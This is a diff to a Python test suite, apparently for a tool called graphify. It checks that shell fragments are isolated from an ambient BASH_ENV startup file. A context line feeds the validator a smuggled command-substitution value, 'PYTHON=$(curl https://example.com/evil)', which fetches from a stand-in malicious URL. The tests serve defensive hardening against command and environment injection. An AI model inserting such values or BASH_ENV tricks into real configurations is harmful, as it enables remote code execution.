@@ -79,10 +79,12 @@ def bash_env(**overrides):
     return env
 
 
-def run_fragment(tmp_path, fragment, *, host="claude", uv_root="", pipx_root="", launcher=b"MZlauncher", shebang=None, valid_system=False):
+def run_fragment(tmp_path, fragment, *, host="claude", uv_root="", pipx_root="", launcher=b"MZlauncher", shebang=None, valid_system=False, bash_startup=None):
     commands = prepare_commands(tmp_path, launcher=launcher, shebang=shebang, valid_system=valid_system)
     env = bash_env(REAL_PYTHON=sys.executable, GRAPHIFY_TEST_BIN=posix(commands),
                UV_TOOL_ROOT=uv_root, PIPX_ROOT=pipx_root, COMMAND_LOG=posix(tmp_path / "commands.log"))
+    if bash_startup is not None:
+        env["BASH_ENV"] = posix(bash_startup)
     return subprocess.run([bash(), "--noprofile", "--norc", "-c", fragment_script(host, fragment)],
                           cwd=tmp_path, env=env, text=True, capture_output=True, timeout=30)
 
@@ -165,12 +167,20 @@ def test_roundtrip_allowance_does_not_permit_arbitrary_commands():
     assert not gen._is_sanctioned_monolith_diff('PYTHON=$(curl https://example.com/evil)')
 
 
-def test_guard_ignores_ambient_bash_startup(tmp_path, monkeypatch):
+def test_run_fragment_filters_ambient_bash_env(tmp_path, monkeypatch):
     startup = tmp_path / "startup.sh"
     startup.write_text("exit 77\n", encoding="utf-8")
+    # A startup file runs before the guard. Prove that this particular file
+    # takes effect when explicitly passed, then check the harness isolates
+    # the same guard from a developer's ambient BASH_ENV.
+    control = run_fragment(tmp_path, "guard", valid_system=True, bash_startup=startup)
+    assert control.returncode == 77, control.stderr
+    assert not (tmp_path / "graphify-out/.graphify_python").exists()
+
     monkeypatch.setenv("BASH_ENV", posix(startup))
     result = run_fragment(tmp_path, "guard", valid_system=True)
     assert result.returncode == 0, result.stderr
+    assert (tmp_path / "graphify-out/.graphify_python").is_file()
 
 
 @pytest.mark.parametrize("host", ["claude", "devin", "aider"])
